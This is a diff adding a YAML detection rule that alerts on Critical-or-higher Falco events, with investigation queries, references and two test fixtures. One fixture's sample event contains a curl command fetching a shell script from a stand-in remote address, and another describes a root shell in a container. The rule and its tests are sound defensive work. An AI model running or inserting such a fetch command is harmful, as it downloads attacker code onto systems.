@@ -1,0 +1,63 @@
+id: cloudsec.falco.critical-priority-alert
+name: Falco alert of priority Critical or above
+description: >
+  Falco raised an alert with priority Critical, Alert or Emergency. Rule authors give those
+  priorities to behaviour with no innocent explanation on a production node, such as a terminal
+  shell in a container or a write below a binary directory.
+severity: high
+status: active
+data_sources: ["falco:alerts"]
+query: |
+  _type=falco:alerts priority=(Emergency Alert Critical)
+window: 5m
+every: 1m
+group_by: [hostname, rule]
+dedup: 1h
+tags: [attack.execution, attack.t1609]
+alert:
+  title: "Falco {{ priority }}: {{ rule }} on {{ hostname }}"
+  fields:
+    - {label: "Rule", value: "{{ rule }}"}
+    - {label: "Priority", value: "{{ priority }}"}
+    - {label: "Host", value: "{{ hostname }}"}
+    - {label: "Output", value: "{{ output }}"}
+false_positives:
+  - "Engineers debugging in a container with kubectl exec."
+investigation:
+  - "Other Falco alerts on the host: _type=falco:alerts hostname=\"{{ hostname }}\" | stats count()
+    as alerts by rule, priority | sort -alerts"
+  - "The same rule elsewhere: _type=falco:alerts rule=\"{{ rule }}\" | stats count() as alerts by
+    hostname, ecs.resource.name"
+  - "Kubernetes API activity around the alert: _type=(k8s:audit aws:eksaudit) verb=(create patch
+    delete) objectRef.resource=(pods deployments daemonsets) | table _time, user.username, verb,
+    objectRef.namespace, objectRef.name, objectRef.subresource"
+references:
+  - "https://falco.org/docs/reference/rules/default-rules/"
+  - "https://attack.mitre.org/techniques/T1609/"
+author: Trailgrep
+license: Apache-2.0
+tests:
+  - name: "fires on a critical alert"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "falco:alerts", "hostname": "worker-03",
+         "output": "Critical A shell was spawned in a container with an attached terminal (user=root k8s.ns=default k8s.pod=web-7d9c5b6f4-x2kqp shell=sh)",
+         "priority": "Critical", "rule": "Terminal shell in container", "source": "syscall",
+         "tags": ["container", "shell"], "time": "2026-12-20T10:07:00Z",
+         "output_fields": {"k8s.ns.name": "default", "k8s.pod.name": "web-7d9c5b6f4-x2kqp",
+         "container.id": "ee97d9c4186f", "container.image.repository": "registry.example.com/web",
+         "user.name": "root"}}
+    expect: {alerts: 1, groups: ["worker-03|Terminal shell in container"]}
+  - name: "quiet for a notice"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "falco:alerts", "hostname": "worker-03",
+         "output": "11:40:02.118204551: Notice Unexpected outbound connection destination (command=curl -s http://203.0.113.80:8080/x.sh connection=10.0.1.25:51822->203.0.113.80:8080 user=www-data container_id=host)",
+         "priority": "Notice", "rule": "Unexpected outbound connection destination",
+         "source": "syscall", "tags": ["network", "mitre_command_and_control"],
+         "time": "2026-12-20T10:07:00Z", "output_fields": {"container.id": "host",
+         "evt.res": "ECONNREFUSED", "evt.time": 1797766802118204551, "fd.cip": "10.0.1.25",
+         "fd.cport": 51822, "fd.l4proto": "tcp", "fd.sip": "203.0.113.80", "fd.sport": 8080,
+         "proc.cmdline": "curl -s http://203.0.113.80:8080/x.sh", "user.name": "www-data",
+         "user.uid": 33}}
+    expect: {alerts: 0}
